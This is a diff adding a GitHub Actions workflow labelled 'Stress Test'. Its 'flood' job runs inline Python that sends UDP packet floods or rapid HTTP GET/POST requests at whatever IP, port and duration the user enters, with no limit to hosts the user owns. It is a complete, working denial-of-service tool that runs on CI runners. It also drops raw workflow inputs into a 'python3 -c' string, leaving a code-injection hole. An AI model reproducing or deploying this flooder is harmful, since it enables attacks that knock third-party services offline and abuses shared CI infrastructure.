@@ -1,0 +1,51 @@
+name: Stress Test
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        description: 'IP цели'
+        required: true
+      port:
+        description: 'Порт'
+        required: true
+      duration:
+        description: 'Длительность (сек)'
+        required: true
+      method:
+        description: 'udp / http'
+        required: true
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Run flood
+        run: |
+          python3 -c "
+import socket, time, random, threading, requests
+target = '${{ inputs.target }}'
+port = int('${{ inputs.port }}')
+duration = int('${{ inputs.duration }}')
+method = '${{ inputs.method }}'
+
+def udp():
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    end = time.time() + duration
+    while time.time() < end:
+        sock.sendto(random._urandom(1400), (target, port))
+
+def http():
+    url = f'http://{target}' if port == 80 else f'https://{target}'
+    end = time.time() + duration
+    while time.time() < end:
+        try:
+            requests.get(url, timeout=1)
+            requests.post(url, data={'x': random._urandom(500)}, timeout=1)
+        except:
+            pass
+
+if method == 'udp':
+    udp()
+else:
+    http()
+"
